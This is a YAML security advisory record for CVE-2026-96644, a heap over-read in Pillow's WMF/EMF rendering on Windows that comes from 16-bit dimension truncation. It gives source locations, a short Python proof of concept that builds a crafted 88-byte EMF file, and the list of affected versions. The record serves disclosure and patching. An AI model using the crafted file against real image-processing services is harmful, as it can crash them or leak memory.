@@ -1,0 +1,216 @@
+advisory_id: GHSA-9v9v-9qvf-h2hj
+datasource_id: github_osv/GHSA-9v9v-9qvf-h2hj
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-9v9v-9qvf-h2hj/GHSA-9v9v-9qvf-h2hj.json
+aliases:
+  - CVE-2026-96644
+summary: |
+  Pillow: Heap over-read in WMF/EMF rendering via 16-bit dimension truncation (Windows builds)
+  ### Summary
+  On Windows builds, Pillow stores EMF and WMF image dimensions without a range check and passes them to the native `drawwmf` handler. That code sizes its allocation from dimensions truncated into 16-bit header fields but copies the result using the full 32-bit dimensions. A crafted metafile that is wide and short passes the decompression-bomb pixel check yet causes a heap over-read.
+
+  ### Details
+  The EMF branch computes the size straight from signed 32-bit header fields and stores it with no positivity or range check:
+
+  - `src/PIL/WmfImagePlugin.py:121-129` reads the bounding box; `:148` stores it; the size reaches the native handler through `src/PIL/WmfImagePlugin.py:56`.
+
+  In the native handler the DIB header fields `bcWidth` and `bcHeight` are 16-bit and truncate the allocation, while the copy length uses the untruncated ints:
+
+  - `src/display.c:793-794` assign the 16-bit fields
+  - `src/display.c:800` sizes the allocation from them
+  - `src/display.c:827` copies `height * ((width * 3 + 3) & -4)` bytes using the full values
+
+  The whole handler is compiled only on Windows (`#ifdef _WIN32`, `src/display.c:33-841`).
+
+  ### PoC
+  ```python
+  import struct
+  from PIL import Image
+
+  def L(v):
+      return struct.pack("<i", v)
+
+  # Minimal EMF header. Bounding box is 70000 x 1, so the pixel count (70000) passes the
+  # decompression-bomb check, but the width truncates to 16 bits for the allocation while
+  # the copy uses 70000.
+  emf  = b"\x01\x00\x00\x00" + L(88)          # record type + size
+  emf += L(0) + L(0) + L(70000) + L(1)        # rclBounds: x0, y0, x1, y1
+  emf += L(0) + L(0) + L(100) + L(100)        # rclFrame (non-zero, used for the dpi calc)
+  emf += b" EMF"                              # signature at offset 40
+  emf += bytes(44)
+  open("poc.emf", "wb").write(emf)
+
+  im = Image.open("poc.emf")
+  print("size:", im.size, "pixels:", im.size[0] * im.size[1])
+  im.load()                                   # over-read happens here on a Windows build
+  ```
+
+  On Linux the first part is observable: the 88-byte file opens, `size` is `(70000, 1)`, and the bomb check passes. The native over-read only exists on Windows because `Image.core.drawwmf` is compiled out elsewhere (on Linux `im.load()` raises `OSError` instead).
+
+  ### Impact
+  CWE-125, out-of-bounds read in a C extension on Windows builds. A crafted EMF or WMF that passes the pixel check can read past a heap buffer, leaking memory or crashing the process.
+impacted_packages:
+  - purl: pkg:pypi/pillow
+    affected_versions: vers:pypi/<13.0.0
+    fixed_versions: vers:pypi/13.0.0
+    affected_packages:
+      - pkg:pypi/pillow@1.0
+      - pkg:pypi/pillow@1.1
+      - pkg:pypi/pillow@1.2
+      - pkg:pypi/pillow@1.3
+      - pkg:pypi/pillow@1.4
+      - pkg:pypi/pillow@1.5
+      - pkg:pypi/pillow@1.6
+      - pkg:pypi/pillow@1.7.0
+      - pkg:pypi/pillow@1.7.1
+      - pkg:pypi/pillow@1.7.2
+      - pkg:pypi/pillow@1.7.3
+      - pkg:pypi/pillow@1.7.4
+      - pkg:pypi/pillow@1.7.5
+      - pkg:pypi/pillow@1.7.6
+      - pkg:pypi/pillow@1.7.7
+      - pkg:pypi/pillow@1.7.8
+      - pkg:pypi/pillow@2.0.0
+      - pkg:pypi/pillow@2.1.0
+      - pkg:pypi/pillow@2.2.0
+      - pkg:pypi/pillow@2.2.1
+      - pkg:pypi/pillow@2.2.2
+      - pkg:pypi/pillow@2.3.0
+      - pkg:pypi/pillow@2.3.1
+      - pkg:pypi/pillow@2.3.2
+      - pkg:pypi/pillow@2.4.0
+      - pkg:pypi/pillow@2.5.0
+      - pkg:pypi/pillow@2.5.1
+      - pkg:pypi/pillow@2.5.2
+      - pkg:pypi/pillow@2.5.3
+      - pkg:pypi/pillow@2.6.0
+      - pkg:pypi/pillow@2.6.1
+      - pkg:pypi/pillow@2.6.2
+      - pkg:pypi/pillow@2.7.0
+      - pkg:pypi/pillow@2.8.0
+      - pkg:pypi/pillow@2.8.1
+      - pkg:pypi/pillow@2.8.2
+      - pkg:pypi/pillow@2.9.0
+      - pkg:pypi/pillow@3.0.0
+      - pkg:pypi/pillow@3.1.0rc1
+      - pkg:pypi/pillow@3.1.0
+      - pkg:pypi/pillow@3.1.1
+      - pkg:pypi/pillow@3.1.2
+      - pkg:pypi/pillow@3.2.0
+      - pkg:pypi/pillow@3.3.0
+      - pkg:pypi/pillow@3.3.1
+      - pkg:pypi/pillow@3.3.2
+      - pkg:pypi/pillow@3.3.3
+      - pkg:pypi/pillow@3.4.0
+      - pkg:pypi/pillow@3.4.1
+      - pkg:pypi/pillow@3.4.2
+      - pkg:pypi/pillow@4.0.0
+      - pkg:pypi/pillow@4.1.0
+      - pkg:pypi/pillow@4.1.1
+      - pkg:pypi/pillow@4.2.0
+      - pkg:pypi/pillow@4.2.1
+      - pkg:pypi/pillow@4.3.0
+      - pkg:pypi/pillow@5.0.0
+      - pkg:pypi/pillow@5.1.0
+      - pkg:pypi/pillow@5.2.0
+      - pkg:pypi/pillow@5.3.0
+      - pkg:pypi/pillow@5.4.0.dev0
+      - pkg:pypi/pillow@5.4.0
+      - pkg:pypi/pillow@5.4.1
+      - pkg:pypi/pillow@6.0.0
+      - pkg:pypi/pillow@6.1.0
+      - pkg:pypi/pillow@6.2.0
+      - pkg:pypi/pillow@6.2.1
+      - pkg:pypi/pillow@6.2.2
+      - pkg:pypi/pillow@7.0.0
+      - pkg:pypi/pillow@7.1.0
+      - pkg:pypi/pillow@7.1.1
+      - pkg:pypi/pillow@7.1.2
+      - pkg:pypi/pillow@7.2.0
+      - pkg:pypi/pillow@8.0.0
+      - pkg:pypi/pillow@8.0.1
+      - pkg:pypi/pillow@8.1.0
+      - pkg:pypi/pillow@8.1.1
+      - pkg:pypi/pillow@8.1.2
+      - pkg:pypi/pillow@8.2.0
+      - pkg:pypi/pillow@8.3.0
+      - pkg:pypi/pillow@8.3.1
+      - pkg:pypi/pillow@8.3.2
+      - pkg:pypi/pillow@8.4.0
+      - pkg:pypi/pillow@9.0.0
+      - pkg:pypi/pillow@9.0.1
+      - pkg:pypi/pillow@9.1.0
+      - pkg:pypi/pillow@9.1.1
+      - pkg:pypi/pillow@9.2.0
+      - pkg:pypi/pillow@9.3.0
+      - pkg:pypi/pillow@9.4.0
+      - pkg:pypi/pillow@9.5.0
+      - pkg:pypi/pillow@10.0.0
+      - pkg:pypi/pillow@10.0.1
+      - pkg:pypi/pillow@10.1.0
+      - pkg:pypi/pillow@10.2.0
+      - pkg:pypi/pillow@10.3.0
+      - pkg:pypi/pillow@10.4.0
+      - pkg:pypi/pillow@11.0.0
+      - pkg:pypi/pillow@11.1.0
+      - pkg:pypi/pillow@11.2.1
+      - pkg:pypi/pillow@11.3.0
+      - pkg:pypi/pillow@12.0.0
+      - pkg:pypi/pillow@12.1.0
+      - pkg:pypi/pillow@12.1.1
+      - pkg:pypi/pillow@12.2.0
+      - pkg:pypi/pillow@12.3.0
+    fixed_packages:
+      - pkg:pypi/pillow@13.0.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/python-pillow/pillow
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/python-pillow/pillow
+        commit: 4cf46bee338304c5c8968fd7f132ba0d40c428b7
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '7.1'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:P/VC:L/VI:N/VA:H/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-9v9v-9qvf-h2hj/GHSA-9v9v-9qvf-h2hj.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-125
+references:
+  - url: https://github.com/python-pillow/Pillow
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/commit/4cf46bee338304c5c8968fd7f132ba0d40c428b7
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/pull/10120
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/releases/tag/13.0.0
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/security/advisories/GHSA-9v9v-9qvf-h2hj
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-96644
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-22 16:03:14+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.4'
+  risk_score: '3.2'
